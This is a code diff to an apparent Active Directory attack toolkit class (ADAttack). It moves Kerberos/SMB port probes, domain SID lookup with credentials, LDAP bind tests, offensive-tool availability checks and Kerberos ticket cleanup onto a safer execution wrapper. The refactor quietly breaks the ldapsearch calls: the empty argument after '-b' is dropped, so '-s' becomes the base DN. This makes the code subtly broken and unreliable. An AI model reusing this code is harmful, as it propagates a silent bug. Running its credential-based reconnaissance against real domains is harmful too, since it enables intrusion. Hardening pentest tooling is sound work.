-        output = self.run_command(f"nc -zv {target} 88 2>&1 || echo 'Kerberos port closed'", timeout=10)
+        output = safe_exec.run_or(["nc", "-zv", f"{target}", "88"], fallback='Kerberos port closed', timeout=10)
         self.results['kerberos_check'] = output
         return output
 
     def utility_check_smb_port(self, target):
         """Check if SMB port is open"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Checking SMB port on {target}")
-        output = self.run_command(f"nc -zv {target} 445 2>&1 || echo 'SMB port closed'", timeout=10)
+        output = safe_exec.run_or(["nc", "-zv", f"{target}", "445"], fallback='SMB port closed', timeout=10)
         self.results['smb_check'] = output
         return output
 
     def utility_get_domain_sid(self, target, domain, username, password):
         """Extract domain SID"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Extracting domain SID from {target}")
-        output = self.run_command(
-            f"lookupsid.py {domain}/{username}:{password}@{target} 2>/dev/null | head -5",
-            timeout=30
-        )
+        output = safe_exec.run_lines(["lookupsid.py", f"{domain}/{username}:{password}@{target}"], head=5, timeout=30)
         self.results['domain_sid'] = output
         return output
 
     def utility_get_dc_ip(self, domain):
         """Resolve domain controller IP"""
+        domain = safe_exec.validate_arg(domain, field="domain")
         self.log(f"[*] Resolving DC for {domain}")
         output = self.run_command(f"nslookup -type=SRV _ldap._tcp.{domain}", timeout=10)
         self.results['dc_ip'] = output
@@ -999,17 +1099,12 @@ class ADAttack:
 
     def utility_test_ldap_bind(self, target, username="", password=""):
         """Test LDAP bind credentials"""
+        target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Testing LDAP bind on {target}")
         if username and password:
-            output = self.run_command(
-                f"ldapsearch -x -H ldap://{target} -D '{username}' -w '{password}' -b '' -s base namingContexts 2>&1 | head -10",
-                timeout=15
-            )
+            output = safe_exec.run_lines(["ldapsearch", "-x", "-H", f"ldap://{target}", "-D", f"{username}", "-w", f"{password}", "-b", "-s", "base", "namingContexts"], head=10, timeout=15)
         else:
-            output = self.run_command(
-                f"ldapsearch -x -H ldap://{target} -b '' -s base namingContexts 2>&1 | head -10",
-                timeout=15
-            )
+            output = safe_exec.run_lines(["ldapsearch", "-x", "-H", f"ldap://{target}", "-b", "-s", "base", "namingContexts"], head=10, timeout=15)
         self.results['ldap_bind_test'] = output
         return output
 
@@ -1066,21 +1161,21 @@ class ADAttack:
         """Get module version and tool availability"""
         self.log("[*] Checking tool availability")
         tools = {
-            'crackmapexec': self.run_command("which crackmapexec 2>/dev/null || echo 'not found'"),
-            'impacket': self.run_command("which impacket-smbclient 2>/dev/null || echo 'not found'"),
-            'smbclient': self.run_command("which smbclient 2>/dev/null || echo 'not found'"),
-            'ldapsearch': self.run_command("which ldapsearch 2>/dev/null || echo 'not found'"),
-            'enum4linux': self.run_command("which enum4linux 2>/dev/null || echo 'not found'"),
-            'xfreerdp': self.run_command("which xfreerdp 2>/dev/null || echo 'not found'"),
-            'evil-winrm': self.run_command("which evil-winrm 2>/dev/null || echo 'not found'"),
-            'secretsdump': self.run_command("which secretsdump.py 2>/dev/null || echo 'not found'"),
+            'crackmapexec': safe_exec.sh_text("which crackmapexec 2>/dev/null || echo 'not found'"),
+            'impacket': safe_exec.sh_text("which impacket-smbclient 2>/dev/null || echo 'not found'"),
+            'smbclient': safe_exec.sh_text("which smbclient 2>/dev/null || echo 'not found'"),
+            'ldapsearch': safe_exec.sh_text("which ldapsearch 2>/dev/null || echo 'not found'"),
+            'enum4linux': safe_exec.sh_text("which enum4linux 2>/dev/null || echo 'not found'"),
+            'xfreerdp': safe_exec.sh_text("which xfreerdp 2>/dev/null || echo 'not found'"),
+            'evil-winrm': safe_exec.sh_text("which evil-winrm 2>/dev/null || echo 'not found'"),
+            'secretsdump': safe_exec.sh_text("which secretsdump.py 2>/dev/null || echo 'not found'"),
         }
         return tools
 
     def cleanup_all(self):
         """Cleanup all temporary files"""
         self.log("[*] Cleaning up temporary files")
-        output = self.run_command(
+        _ = safe_exec.sh_text(
             "rm -f /tmp/*.kirbi /tmp/*.ccache /tmp/*.txt 2>/dev/null || echo 'Cleanup complete'"
         )
         self.clear_captures()
